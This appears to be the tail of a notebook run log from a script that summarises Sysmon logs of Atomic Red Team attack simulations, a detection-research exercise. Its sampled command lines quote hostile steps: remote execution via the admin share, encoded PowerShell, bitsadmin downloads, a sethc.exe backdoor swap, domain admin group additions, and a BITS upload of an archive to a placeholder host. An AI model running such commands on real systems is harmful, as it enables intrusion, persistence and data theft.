+,{"stream_name":"stdout","time":245.09957288,"data":"   16:20:56.323                cmd.exe -\u003e cmd.exe                | C:\\Windows\\system32\\cmd.exe  /Q /c C:\\Windows\\rIIBPrqF.bat \n"}
+,{"stream_name":"stdout","time":245.099686963,"data":"   16:20:56.311           services.exe -\u003e cmd.exe                | C:\\Windows\\system32\\cmd.exe /Q /c echo cd  ^\u003e \\\\127.0.0.1\\C$\\__output 2^\u003e^\u00261 \u003e C:\\Windows\\rIIBPrqF.bat \u0026 C:\\Windows\\system32\\cmd.exe /Q /c C:\\Windows\\\n"}
+,{"stream_name":"stdout","time":245.101020751,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":245.118628958,"data":"\n"}
+,{"stream_name":"stdout","time":245.118657782,"data":"### datasets/attack_techniques/T1649/atomic_red_team/certwrite_windows-sysmon.log | lines 50 parsed 50\n"}
+,{"stream_name":"stdout","time":245.121204998,"data":"  EventIDs: {'11': 50}\n"}
+,{"stream_name":"stdout","time":245.122013694,"data":"  hosts: {'win-dc-mhaag-attack-range-84.attackrange.local': 50} | span: 2023-02-07 18:31:33.628523200+00:00 -\u003e 2023-02-08 13:01:11.065939500+00:00 (0 days 18:29:37.437416300)\n"}
+,{"stream_name":"stdout","time":245.122032584,"data":"  fields: ['Computer', 'CreationUtcTime', 'EventID', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetFilename', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":245.123700691,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":245.124829474,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":245.142021535,"data":"\n"}
+,{"stream_name":"stdout","time":245.142048945,"data":"### datasets/attack_techniques/T1556.001/atomic_red_team/iso_windows-sysmon.log | lines 13 parsed 10\n"}
+,{"stream_name":"stdout","time":245.14501937,"data":"  EventIDs: {'23': 6, '1': 3, '11': 1}\n"}
+,{"stream_name":"stdout","time":245.14574006,"data":"  hosts: {'win-dc-mhaag-attack-range-702.attackrange.local': 10} | span: 2022-03-29 18:38:40.441830+00:00 -\u003e 2022-03-29 19:25:46.660834700+00:00 (0 days 00:47:06.219004700)\n"}
+,{"stream_name":"stdout","time":245.145758798,"data":"  fields: ['Archived', 'CommandLine', 'Company', 'Computer', 'CreationUtcTime', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'IsExecutable', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TargetFilename', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":245.146578762,"data":"  process creations: 3\n"}
+,{"stream_name":"stdout","time":245.146731786,"data":"   19:22:26.849         powershell.exe -\u003e powershell.exe         | \"powershell.exe\" \u0026 {Mount-DiskImage -ImagePath \\\"\"C:\\AtomicRedTeam\\atomics\\T1553.005\\bin\\T1553.005.iso\\\"\"}\n"}
+,{"stream_name":"stdout","time":245.146899357,"data":"   19:22:05.679         powershell.exe -\u003e powershell.exe         | \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" \u0026 {if (Test-Path C:\\AtomicRedTeam\\atomics\\T1553.005\\bin\\FeelTheBurn.iso) {exit 0} else {ex\n"}
+,{"stream_name":"stdout","time":245.147050508,"data":"   19:22:04.870         powershell.exe -\u003e powershell.exe         | \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" \u0026 {if (Test-Path C:\\AtomicRedTeam\\atomics\\T1553.005\\bin\\T1553.005.iso) {exit 0} else {exit\n"}
+,{"stream_name":"stdout","time":245.148231058,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 3\n"}
+,{"stream_name":"stdout","time":245.165693694,"data":"\n"}
+,{"stream_name":"stdout","time":245.165722348,"data":"### datasets/attack_techniques/T1112/atomic_red_team/windows-sysmon-webview.log | lines 36 parsed 36\n"}
+,{"stream_name":"stdout","time":245.168387668,"data":"  EventIDs: {'13': 36}\n"}
+,{"stream_name":"stdout","time":245.169231917,"data":"  hosts: {'ar-win-dc.attackrange.local': 36} | span: 2024-07-30 15:29:40.122862400+00:00 -\u003e 2024-07-30 15:29:40.557861400+00:00 (0 days 00:00:00.434999)\n"}
+,{"stream_name":"stdout","time":245.169250949,"data":"  fields: ['Computer', 'Details', 'EventID', 'EventType', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetObject', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":245.170801797,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":245.171984864,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":245.181723599,"data":"\n"}
+,{"stream_name":"stdout","time":245.181749926,"data":"all sampled process creations: 382\n"}
+,{"stream_name":"stdout","time":245.183906495,"data":"top parents:\n"}
+,{"stream_name":"stdout","time":245.183928834,"data":" parent\n"}
+,{"stream_name":"stdout","time":245.183933368,"data":"splunkd.exe       210\n"}
+,{"stream_name":"stdout","time":245.183938064,"data":"powershell.exe     81\n"}
+,{"stream_name":"stdout","time":245.183941561,"data":"cmd.exe            48\n"}
+,{"stream_name":"stdout","time":245.183945106,"data":"csc.exe            13\n"}
+,{"stream_name":"stdout","time":245.18394918,"data":"WmiPrvSE.exe        9\n"}
+,{"stream_name":"stdout","time":245.183952619,"data":"winrshost.exe       8\n"}
+,{"stream_name":"stdout","time":245.183956011,"data":"svchost.exe         7\n"}
+,{"stream_name":"stdout","time":245.18395969,"data":"firefox.exe         2\n"}
+,{"stream_name":"stdout","time":245.183963114,"data":"net.exe             2\n"}
+,{"stream_name":"stdout","time":245.183966801,"data":"explorer.exe        1\n"}
+,{"stream_name":"stdout","time":245.183970557,"data":"services.exe        1\n"}
+,{"stream_name":"stdout","time":245.185349324,"data":"top parent cmdlines (first 160 chars):\n"}
+,{"stream_name":"stdout","time":245.185368868,"data":" pcmd\n"}
+,{"stream_name":"stdout","time":245.185373646,"data":"\"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunkd.exe\" service                                                                                                 210\n"}
+,{"stream_name":"stdout","time":245.185378282,"data":"\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"                                                                                                          40\n"}
+,{"stream_name":"stdout","time":245.185382762,"data":"\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand JgBjAGgAYwBwAC4AYwBvAG0AIAA     20\n"}
+,{"stream_name":"stdout","time":245.18538721,"data":"\"powershell.exe\" -noninteractive -encodedcommand WwBDAG8AbgBzAG8AbABlAF0AOgA6AEkAbgBwAHUAdABFAG4AYwBvAGQAaQBuAGcAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFQAZQB4AHQ     13\n"}
+,{"stream_name":"stdout","time":245.185391222,"data":"C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding                                                                                                             9\n"}
+,{"stream_name":"stdout","time":245.185404979,"data":"C:\\Windows\\system32\\cmd.exe /C PowerShell -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgBvAFAAcgBvA      8\n"}
+,{"stream_name":"stdout","time":245.185409348,"data":"PowerShell  -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgBvAFAAcgBvAGYAaQBsAGUAIAAtAE4AbwBuAEkAbgB      8\n"}
+,{"stream_name":"stdout","time":245.185413453,"data":"C:\\Windows\\system32\\WinrsHost.exe -Embedding                                                                                                                          8\n"}
+,{"stream_name":"stdout","time":245.185417226,"data":"C:\\Windows\\system32\\svchost.exe -k DcomLaunch                                                                                                                         7\n"}
+,{"stream_name":"stdout","time":245.185420967,"data":"\"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /create AtomicBITS \u0026 bitsadmin.exe /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-      6\n"}
+,{"stream_name":"stdout","time":245.185425673,"data":"\"cmd.exe\" /c mkdir \"%TEMP%\\art-expand-out\" \u003enul 2\u003e\u00261 \u0026 echo hello from atomic red team \u003e \"C:\\AtomicRedTeam\\atomics\\T1140\\src\\art-expand-source.txt\" \u0026 makecab \"C      4\n"}
+,{"stream_name":"stdout","time":245.185431884,"data":"\"cmd.exe\" /c mkdir \"C:\\ProgramData\" \u003enul 2\u003e\u00261 \u0026 echo hello from atomic red team \u003e \"C:\\AtomicRedTeam\\atomics\\T1140\\src\\art-expand-source.txt\" \u0026 makecab \"C:\\Atomi      3\n"}
+,{"stream_name":"stdout","time":245.185436767,"data":"\"C:\\Windows\\system32\\net.exe\" group \"ESX Admins\" /domain /add                                                                                                         2\n"}
+,{"stream_name":"stdout","time":245.185440885,"data":"\"C:\\Windows\\system32\\cmd.exe\" /c \"nltest /domain_trusts\"                                                                                                              2\n"}
+,{"stream_name":"stdout","time":245.185445142,"data":"\"C:\\Program Files\\Mozilla Firefox\\firefox.exe\"                                                                                                                        2\n"}
+,{"stream_name":"stdout","time":245.185449065,"data":"\"cmd.exe\" /c \"odbcconf.exe /S /A {REGSVR \"C:\\AtomicRedTeam\\atomics\\T1218.008\\src\\Win32\\T1218-2.dll\"}\"                                                                 2\n"}
+,{"stream_name":"stdout","time":245.18545388,"data":"\"C:\\Windows\\system32\\cmd.exe\" /c \"copy C:\\Windows\\System32\\sethc.exe C:\\Windows\\System32\\sethc_backup.exe \u0026 takeown /F C:\\Windows\\System32\\sethc.exe /A \u0026 icacls      2\n"}
+,{"stream_name":"stdout","time":245.18545873,"data":"cmd.exe /c powershell.exe -NoProfile -Command \"Start-BitsTransfer -Source C:\\Users\\Public\\Documents\\archive.zip -Destination https://example.invalid/archive.zip      1\n"}
+,{"stream_name":"stdout","time":245.185463101,"data":"\"C:\\Windows\\system32\\cmd.exe\" /c \"set \"SYSTEMROOT=C:\\Windows\\Temp\" \u0026\u0026 cmd /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/redcanaryco/      1\n"}
+,{"stream_name":"stdout","time":245.185467165,"data":"\"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/at      1\n"}
+,{"stream_name":"stdout","time":245.18547156,"data":"\n"}
+,{"stream_name":"stdout","time":245.1854751,"data":"DONE\n"}
+,{"stream_name":"stderr","time":248.287841695,"data":"/usr/local/lib/python3.13/dist-packages/mistune.py:435: SyntaxWarning: invalid escape sequence '\\|'\n"}
+,{"stream_name":"stderr","time":248.287892749,"data":"  cells[i][c] = re.sub('\\\\\\\\\\|', '|', cell)\n"}
+,{"stream_name":"stderr","time":248.675114482,"data":"/usr/local/lib/python3.13/dist-packages/nbconvert/filters/filter_links.py:36: SyntaxWarning: invalid escape sequence '\\_'\n"}
+,{"stream_name":"stderr","time":248.675147461,"data":"  text = re.sub(r'_', '\\_', text) # Escape underscores in display text\n"}
+,{"stream_name":"stderr","time":250.876816797,"data":"[NbConvertApp] Converting notebook __script__.ipynb to html\n"}
+,{"stream_name":"stderr","time":252.342255352,"data":"[NbConvertApp] Writing 343611 bytes to __results__.html\n"}
+]
